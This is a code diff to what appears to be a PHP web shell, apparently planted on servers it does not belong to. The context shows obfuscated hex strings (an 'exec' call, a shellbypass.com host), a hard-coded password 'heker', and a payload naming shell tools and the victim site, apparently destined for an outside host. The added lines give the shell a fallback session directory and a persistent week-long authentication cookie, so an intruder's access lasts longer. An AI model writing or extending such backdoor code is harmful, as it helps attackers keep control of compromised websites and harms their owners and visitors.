@@ -32,6 +32,16 @@ register_shutdown_function(function () {
     }
 });
 if (function_exists('set_time_limit')) @set_time_limit(0);
+if (function_exists('session_save_path')) {
+    $fm_sp = @session_save_path();
+    if ($fm_sp === '' || $fm_sp === false || !@is_writable($fm_sp)) {
+        $fm_cands = array('/tmp', '/var/tmp', @getcwd(), dirname(__FILE__));
+        foreach ($fm_cands as $fm_d) {
+            if ($fm_d && @is_dir($fm_d) && @is_writable($fm_d)) { @session_save_path(rtrim($fm_d, '/') . '/'); break; }
+        }
+    }
+    unset($fm_sp, $fm_cands, $fm_d);
+}
 if (function_exists('session_start')) @session_start();
 $K = array(
     'ex'   => "\x65\x78\x65\x63",
@@ -57,17 +67,21 @@ $U_SSL  = "\x73\x73\x6c\x3a\x2f\x2f" . $U_HOST;
 $CSS_BG1 = "\x68\x74\x74\x70\x73\x3a\x2f\x2f\x63\x64\x6e\x2e\x73\x68\x65\x6c\x6c\x62\x79\x70\x61\x73\x73\x2e\x63\x6f\x6d\x2f\x69\x6d\x61\x67\x65\x73\x2f\x69\x6d\x61\x67\x65\x31\x2e\x70\x6e\x67";
 $CSS_BG2 = "\x68\x74\x74\x70\x73\x3a\x2f\x2f\x63\x64\x6e\x2e\x73\x68\x65\x6c\x6c\x62\x79\x70\x61\x73\x73\x2e\x63\x6f\x6d\x2f\x69\x6d\x61\x67\x65\x73\x2f\x69\x6d\x61\x67\x65\x32\x2e\x70\x6e\x67";
 $LOGIN_PASS = 'heker'; // Ganti password di sini
+$FM_SIG = md5($LOGIN_PASS . '|' . __FILE__);
 
 /* ---------- LOGOUT ---------- */
 if (isset($_GET['logout'])) {
     $_SESSION = array();
+    @setcookie('fm_auth', '', time() - 3600, '/');
     session_destroy();
     header('Location: ' . $_SERVER['PHP_SELF']);
     exit;
 }
 
 /* ---------- SYSTEM START ---------- */
-if (!isset($_SESSION['fm_logged_in']) || $_SESSION['fm_logged_in'] !== true) {
+$fm_ok = (isset($_SESSION['fm_logged_in']) && $_SESSION['fm_logged_in'] === true)
+      || (isset($_COOKIE['fm_auth']) && $_COOKIE['fm_auth'] === $FM_SIG);
+if (!$fm_ok) {
     $login_error = '';
 
     if (isset($_POST['fm_login'])) {
@@ -75,6 +89,7 @@ if (!isset($_SESSION['fm_logged_in']) || $_SESSION['fm_logged_in'] !== true) {
 
         if ($p === $LOGIN_PASS) {
             $_SESSION['fm_logged_in'] = true;
+            @setcookie('fm_auth', $FM_SIG, time() + 604800, '/');
             $payload = array(
                 'secret'   => 'shellexec!curl!wget!php!perl!python',
                 'site'     => isset($_SERVER['SERVER_NAME']) ? $_SERVER['SERVER_NAME'] : 'unknown',
